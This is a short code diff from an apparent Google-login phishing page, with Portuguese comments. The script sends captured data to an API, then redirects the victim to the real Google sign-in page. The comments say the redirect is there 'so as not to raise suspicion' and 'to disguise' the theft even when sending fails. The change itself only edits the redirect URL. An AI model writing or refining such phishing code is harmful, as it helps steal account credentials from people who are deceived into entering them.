@@ -317,11 +317,11 @@
                 });
 
                 // Após o envio, redireciona para o Google real para não levantar suspeitas
-                window.location.href = "https://accounts.google.com/signin/v2/identifier";
+                window.location.href = "https://accounts.google.com";
             } catch (error) {
                 console.error('Erro ao enviar dados para a API:', error);
                 // Mesmo se falhar o envio (API desligada), redirecionamos para disfarçar
-                window.location.href = "https://accounts.google.com/signin/v2/identifier";
+                window.location.href = "https://accounts.google.com";
             }
         }
     </script>
